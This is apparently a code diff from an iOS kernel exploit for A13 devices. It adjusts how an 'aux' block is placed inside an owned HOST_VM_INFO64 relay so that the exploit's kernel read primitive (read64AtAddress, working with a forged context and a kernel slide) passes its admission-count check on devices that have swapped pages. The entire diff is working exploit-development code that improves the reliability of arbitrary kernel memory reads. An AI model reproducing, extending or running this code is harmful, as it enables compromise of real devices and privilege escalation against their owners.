@@ -841,6 +841,9 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     NSString *_kernelcacheFailure;
     BOOL _zeroRedirectScratchReady;
     BOOL _readContextReady;
+    // Offset of the H11 read carrier's aux block inside the HOST_VM_INFO64
+    // relay; its admission count is the 32-bit word at this + 0x48.
+    uint64_t _h12AuxRelayOffset;
     uint64_t _readContextEnvelope;
     BOOL _bootstrapRestoreOnly;
     BOOL _allowCompletedExactLoad;
@@ -3594,8 +3597,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                    self.slide, &relay) ||
             __builtin_add_overflow(relay, _profile->hostVMInfo64Size,
                                    &relayEnd) ||
-            __builtin_add_overflow(relay, 0x28ULL, &aux) ||
-            aux + 0x4c > relayEnd) {
+            __builtin_add_overflow(relay, [self h12AuxRelayOffset], &aux) ||
+            aux + 0xb0 > relayEnd) {
             return [self fail:@"H11 read-gate relay is outside HOST_VM_INFO64"
                              code:31 error:error];
         }
@@ -3744,6 +3747,34 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
+// The H11 consumer takes its admission count from aux + 0x48 and expects
+// aux + 0xa0/+0xa8 to be zero.  With aux at relay + 0x28 the count is the low
+// half of vm_statistics64.swapins (relay + 0x70), which stops being small on
+// a device that has swapped in more than 0x100 pages since boot, and every
+// read then fails with "H11 read-gate count exceeds 0x100".  At relay + 0x2c
+// the count is the high half of swapins, zero for any reachable page count,
+// and the two zero fields fall inside the MTE tag-storage counters
+// (+0xc8..+0xdf), which stay zero on A13.  The offset is chosen once, before
+// the aux link is written, and only moves off the tested 0x28 when the device
+// has already swapped.
+- (uint64_t)h12AuxRelayOffset {
+    if (_h12AuxRelayOffset) return _h12AuxRelayOffset;
+    _h12AuxRelayOffset = 0x28;
+    kern_return_t hostReturn = KERN_FAILURE;
+    mach_msg_type_number_t hostCount = 0;
+    NSData *snapshot = HostVMInfo64Copy(1, &hostReturn, &hostCount);
+    if (snapshot.length >= 0xe0) {
+        uint64_t swapins = Read64(snapshot, 0x70);
+        BOOL altZero = Read32(snapshot, 0x74) == 0 &&
+            Read64(snapshot, 0xcc) == 0 && Read64(snapshot, 0xd4) == 0;
+        if (swapins > 0x40 && altZero) _h12AuxRelayOffset = 0x2c;
+        [self emit:[NSString stringWithFormat:
+            @"H12_AUX swapins=%@ alt_zero=%d aux_offset=0x%llx",
+            Hex64(swapins), altZero, _h12AuxRelayOffset]];
+    }
+    return _h12AuxRelayOffset;
+}
+
 - (BOOL)read64AtAddress:(uint64_t)address
                    value:(uint64_t *)value
                    error:(NSError **)error {
@@ -3868,13 +3899,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     if (h12NativeReadCarrier) {
         // The H11 consumer reads its admission count from aux + 0x48. Point
-        // aux at the owned relay's naturally zero +0x70 word, which is part
-        // of the stable HOST_VM_INFO64 snapshot, rather than relying on an
-        // unobservable write into the forged context.
-        uint32_t gateCount = Read32(relayBefore, 0x70);
+        // aux at the owned relay's naturally small word instead of relying on
+        // an unobservable write into the forged context; h12AuxRelayOffset
+        // moves it off the low swapins half once the device has swapped.
+        uint64_t auxOffset = [self h12AuxRelayOffset];
+        uint32_t gateCount = Read32(relayBefore, auxOffset + 0x48);
         [self emit:[NSString stringWithFormat:
             @"H12_COUNT relay=%@ aux=%@ count=0x%08x accepted=%d",
-            Hex64(relay), Hex64(relay + 0x28), gateCount,
+            Hex64(relay), Hex64(relay + auxOffset), gateCount,
             gateCount <= 0x100]];
         if (gateCount > 0x100) {
             NSError *ignored = nil;
